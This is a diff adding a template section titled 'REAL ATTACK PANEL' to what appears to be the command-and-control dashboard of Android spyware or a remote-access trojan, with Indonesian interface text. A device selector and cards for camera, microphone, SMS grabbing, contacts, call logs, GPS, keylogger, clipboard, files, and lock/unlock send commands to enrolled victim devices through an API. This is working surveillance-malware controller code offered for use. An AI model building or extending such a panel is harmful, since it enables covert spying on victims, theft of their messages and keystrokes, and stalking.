@@ -1,0 +1,286 @@
+<!-- REAL ATTACK SECTION -->
+<div class="attack-section">
+    <h2 class="section-title">⚡ REAL ATTACK PANEL</h2>
+    
+    <div class="attack-filters">
+        <select id="attackDevice" class="attack-select">
+            <option value="">Pilih Device Target</option>
+            {% for d in devices %}
+            <option value="{{ d.id }}">{{ d.device_name or d.device_id[:10] }}</option>
+            {% endfor %}
+        </select>
+    </div>
+    
+    <div class="attack-grid">
+        <div class="attack-card" onclick="sendAttack('screenshot')">
+            <div class="attack-icon">📸</div>
+            <div class="attack-name">Screen Capture</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('camera_front')">
+            <div class="attack-icon">📷</div>
+            <div class="attack-name">Front Camera</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('camera_back')">
+            <div class="attack-icon">📷</div>
+            <div class="attack-name">Back Camera</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('mic')">
+            <div class="attack-icon">🎤</div>
+            <div class="attack-name">Microphone</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('sms')">
+            <div class="attack-icon">📱</div>
+            <div class="attack-name">SMS Grabber</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('contacts')">
+            <div class="attack-icon">📇</div>
+            <div class="attack-name">Contacts</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('calls')">
+            <div class="attack-icon">📞</div>
+            <div class="attack-name">Call Logs</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('location')">
+            <div class="attack-icon">📍</div>
+            <div class="attack-name">GPS Location</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('apps')">
+            <div class="attack-icon">📱</div>
+            <div class="attack-name">Installed Apps</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('wifi')">
+            <div class="attack-icon">📶</div>
+            <div class="attack-name">WiFi Scan</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('files')">
+            <div class="attack-icon">📁</div>
+            <div class="attack-name">File Manager</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('keylogger')">
+            <div class="attack-icon">⌨️</div>
+            <div class="attack-name">Keylogger</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('lock')">
+            <div class="attack-icon">🔒</div>
+            <div class="attack-name">Lock Device</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('unlock')">
+            <div class="attack-icon">🔓</div>
+            <div class="attack-name">Unlock Device</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('vibrate')">
+            <div class="attack-icon">📳</div>
+            <div class="attack-name">Vibrate</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('torch')">
+            <div class="attack-icon">🔦</div>
+            <div class="attack-name">Torch</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('reboot')">
+            <div class="attack-icon">🔄</div>
+            <div class="attack-name">Reboot Device</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('notifications')">
+            <div class="attack-icon">🔔</div>
+            <div class="attack-name">Notifications</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+        <div class="attack-card" onclick="sendAttack('clipboard')">
+            <div class="attack-icon">📋</div>
+            <div class="attack-name">Clipboard</div>
+            <span class="attack-badge real">REAL TIME</span>
+        </div>
+    </div>
+    
+    <div id="attackResult" class="result-box" style="display: none;">
+        <h3 class="result-title">📊 Attack Result</h3>
+        <pre id="attackResultContent" class="result-content"></pre>
+    </div>
+</div>
+
+<style>
+.attack-section {
+    margin-top: 30px;
+    padding: 20px;
+    background: var(--glass);
+    border-radius: 20px;
+    border: 1px solid var(--glass-border);
+}
+
+.section-title {
+    color: var(--primary);
+    font-size: 24px;
+    margin-bottom: 20px;
+}
+
+.attack-filters {
+    margin-bottom: 20px;
+}
+
+.attack-select {
+    width: 100%;
+    max-width: 300px;
+    padding: 12px;
+    background: rgba(0,0,0,0.4);
+    border: 1px solid var(--primary);
+    border-radius: 10px;
+    color: #fff;
+    font-size: 14px;
+}
+
+.attack-select option {
+    background: var(--darker);
+}
+
+.attack-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(160px, 1fr));
+    gap: 15px;
+    margin-top: 20px;
+}
+
+.attack-card {
+    background: rgba(0,0,0,0.4);
+    border: 1px solid var(--glass-border);
+    border-radius: 15px;
+    padding: 15px;
+    text-align: center;
+    cursor: pointer;
+    transition: all 0.3s ease;
+    position: relative;
+    overflow: hidden;
+}
+
+.attack-card::before {
+    content: '';
+    position: absolute;
+    top: -50%;
+    left: -50%;
+    width: 200%;
+    height: 200%;
+    background: linear-gradient(45deg, transparent, rgba(0,255,157,0.1), transparent);
+    transform: rotate(45deg);
+    transition: all 0.5s ease;
+}
+
+.attack-card:hover::before {
+    transform: rotate(45deg) translate(50%, 50%);
+}
+
+.attack-card:hover {
+    border-color: var(--primary);
+    box-shadow: 0 0 30px var(--primary);
+    transform: translateY(-5px);
+}
+
+.attack-icon {
+    font-size: 32px;
+    margin-bottom: 8px;
+}
+
+.attack-name {
+    font-size: 14px;
+    color: #fff;
+    margin-bottom: 8px;
+}
+
+.attack-badge {
+    font-size: 10px;
+    padding: 3px 8px;
+    border-radius: 10px;
+    display: inline-block;
+}
+
+.attack-badge.real {
+    background: linear-gradient(135deg, #ff3366, #ff00e6);
+    color: #fff;
+}
+
+.result-box {
+    margin-top: 30px;
+    padding: 20px;
+    background: rgba(0,0,0,0.6);
+    border: 1px solid var(--primary);
+    border-radius: 15px;
+}
+
+.result-title {
+    color: var(--primary);
+    margin-bottom: 10px;
+}
+
+.result-content {
+    color: #0f0;
+    font-family: monospace;
+    font-size: 12px;
+    white-space: pre-wrap;
+    max-height: 300px;
+    overflow-y: auto;
+    padding: 10px;
+    background: rgba(0,0,0,0.3);
+    border-radius: 10px;
+}
+
+@media (max-width: 768px) {
+    .attack-grid {
+        grid-template-columns: repeat(2, 1fr);
+    }
+}
+</style>
+
+<script>
+function sendAttack(type) {
+    const deviceId = document.getElementById('attackDevice').value;
+    if (!deviceId) {
+        showToast('❌ Pilih device target dulu!');
+        return;
+    }
+    
+    const resultDiv = document.getElementById('attackResult');
+    const resultContent = document.getElementById('attackResultContent');
+    
+    resultDiv.style.display = 'block';
+    resultContent.textContent = '⏳ Mengirim command ' + type + '...';
+    
+    fetch('/api/device/' + deviceId + '/command', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            api_key: '{{ user.api_key }}',
+            command: type
+        })
+    })
+    .then(res => res.json())
+    .then(data => {
+        resultContent.textContent = JSON.stringify(data, null, 2);
+    })
+    .catch(err => {
+        resultContent.textContent = '❌ Error: ' + err;
+    });
+}
+
+function showToast(msg) {
+    const toast = document.createElement('div');
+    toast.className = 'toast';
+    toast.textContent = msg;
+    document.body.appendChild(toast);
+    setTimeout(() => toast.remove(), 2000);
+}
+</script>
